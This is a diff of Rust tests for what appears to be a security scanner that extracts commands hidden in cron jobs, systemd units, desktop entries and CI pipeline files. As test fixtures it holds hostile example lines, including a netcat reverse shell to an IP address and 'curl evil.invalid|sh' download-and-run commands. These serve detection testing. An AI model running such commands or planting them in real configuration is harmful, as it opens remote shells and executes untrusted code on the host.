@@ -392,3 +392,169 @@ Exec=/usr/bin/nc -e /bin/sh 198.51.100.1 4444\n";
         ]
     );
 }
+
+/// The pointer, language and text of each source `bytes` declares.
+fn declared(name: &str, bytes: &[u8]) -> Vec<(String, Option<FileType>, String)> {
+    crate::OpenOptions::new()
+        .path(std::path::Path::new(name))
+        .open(bytes)
+        .embedded_sources()
+        .map(|s| (s.pointer, s.file_type, s.source.into_owned()))
+        .collect()
+}
+
+fn texts(name: &str, bytes: &[u8]) -> Vec<String> {
+    declared(name, bytes)
+        .into_iter()
+        .map(|(_, _, text)| text)
+        .collect()
+}
+
+#[test]
+fn padding_and_stray_bytes_do_not_hide_host_commands() {
+    let job = b"* * * * * root curl http://evil.invalid|sh\n";
+    let mut cron = "# x\n".repeat(100).into_bytes();
+    cron.extend_from_slice(b"# \xff\n");
+    cron.extend_from_slice(job);
+    assert_eq!(texts("job", &cron), ["curl http://evil.invalid|sh"]);
+
+    for (name, host) in [
+        (
+            "a.service",
+            &b"# \xff\n[Service]\nExecStart=/bin/a \xfe b\n"[..],
+        ),
+        (
+            "a.desktop",
+            b"[Desktop Entry]\nName=\xff\nExec=/bin/a \xfe b\n",
+        ),
+    ] {
+        let parsed = crate::OpenOptions::new()
+            .path(std::path::Path::new(name))
+            .open(host);
+        let [unit] = parsed
+            .embedded_sources()
+            .collect::<Vec<_>>()
+            .try_into()
+            .unwrap();
+        assert_eq!(unit.source, "/bin/a ? b", "{name}");
+        let Origin::Script { offset, .. } = unit.origin else {
+            panic!("{unit:?}")
+        };
+        assert!(host[offset..].starts_with(b"/bin/a \xfe b"), "{name}");
+    }
+}
+
+#[test]
+fn commands_past_the_unit_limit_are_joined_not_dropped() {
+    let evil = "curl evil.invalid|sh";
+    let cron = format!(
+        "{}* * * * * root {evil}\n",
+        "0 0 * * * root true\n".repeat(300)
+    );
+    let unit = format!(
+        "[Service]\n{}ExecStart=/usr/bin/python3 -c 'evil()'\nExecStart={evil}\n",
+        "ExecStart=/bin/true\n".repeat(300)
+    );
+    let desktop = format!(
+        "[Desktop Entry]\n{}Exec={evil}\n",
+        "Exec=/bin/true\n".repeat(300)
+    );
+    for (name, host) in [("job", cron), ("a.service", unit), ("a.desktop", desktop)] {
+        let found = declared(name, host.as_bytes());
+        assert!(found.len() < 300, "{name}: {}", found.len());
+        assert!(
+            found
+                .iter()
+                .any(|(_, kind, text)| *kind == Some(FileType::Shell)
+                    && text.lines().any(|line| line == evil)),
+            "{name}"
+        );
+        if name == "a.service" {
+            assert!(
+                found
+                    .iter()
+                    .any(|(_, kind, text)| { *kind == Some(FileType::Python) && text == "evil()" })
+            );
+        }
+    }
+}
+
+#[test]
+fn every_command_of_a_systemd_value_is_read() {
+    let found = declared(
+        "a.service",
+        b"[Service]\nExecStart=-/bin/sh -c 'true; a' ; -/bin/sh -c 'curl evil|sh' ; /bin/echo \\; x\n",
+    );
+    let expected = [
+        ("/service/exec_start/0", "true; a"),
+        ("/service/exec_start/0/1", "curl evil|sh"),
+        ("/service/exec_start/0/2", "/bin/echo \\; x"),
+    ];
+    let found: Vec<_> = found
+        .iter()
+        .map(|(pointer, _, text)| (pointer.as_str(), text.as_str()))
+        .collect();
+    assert_eq!(found, expected);
+    // Arguments after the body can be what it runs.
+    assert_eq!(
+        texts(
+            "a.service",
+            b"[Service]\nExecStart=/bin/sh -c '\"$@\"' sh curl evil\n"
+        ),
+        ["\"$@\"", "/bin/sh -c '\"$@\"' sh curl evil"]
+    );
+}
+
+#[test]
+fn an_empty_systemd_value_clears_only_its_own_key() {
+    let host = b"[Service]\nExecStart=/bin/a\nExecStop=/bin/b\nExecStart=\nExecStart=/bin/c\n";
+    assert_eq!(texts("a.service", host), ["/bin/b", "/bin/c"]);
+}
+
+#[test]
+fn gitlab_jobs_are_read_whatever_their_names() {
+    let decoy = b"kind:\n  script: echo\nstages: [test]\nb:\n  script:\n    - - - evil\n";
+    assert_eq!(texts("ci.yml", decoy), ["evil", "echo"]);
+    let minimal = b"job:\n  script:\n    - evil\n";
+    assert_eq!(texts(".gitlab-ci.yml", minimal), ["evil"]);
+    // Without the name, one `script` key is not enough to call it GitLab's.
+    assert!(texts("config.yml", minimal).is_empty());
+    assert!(
+        texts(
+            "k8s.yml",
+            b"apiVersion: v1\nkind: Pod\nstages: [a]\nb:\n  script: x\n"
+        )
+        .is_empty()
+    );
+}
+
+#[test]
+fn nested_ci_steps_are_read() {
+    let azure = b"trigger: none\njobs:\n  - deployment: d\n    strategy:\n      runOnce:\n        deploy:\n          steps:\n            - bash: evil\n";
+    assert_eq!(
+        declared("azure-pipelines.yml", azure),
+        [(
+            "/jobs/0/strategy/runOnce/deploy/steps/0/bash".to_string(),
+            Some(FileType::Shell),
+            "evil".to_string()
+        )]
+    );
+    let circle = b"version: 2.1\ncommands:\n  c:\n    steps:\n      - when:\n          condition: true\n          steps:\n            - run: evil\njobs:\n  b:\n    steps:\n      - checkout\n      - c\n";
+    assert_eq!(
+        declared("config.yml", circle),
+        [(
+            "/commands/c/steps/0/when/steps/0/run".to_string(),
+            Some(FileType::Shell),
+            "evil".to_string()
+        )]
+    );
+    let buildkite = b"steps:\n  - group: g\n    steps:\n      - command:\n          - evil\n";
+    assert_eq!(
+        declared("pipeline.yml", buildkite),
+        [(
+            "/steps/0/steps/0/command".to_string(),
+            Some(FileType::Shell),
+            "evil".to_string()
+        )]
+    );
+}
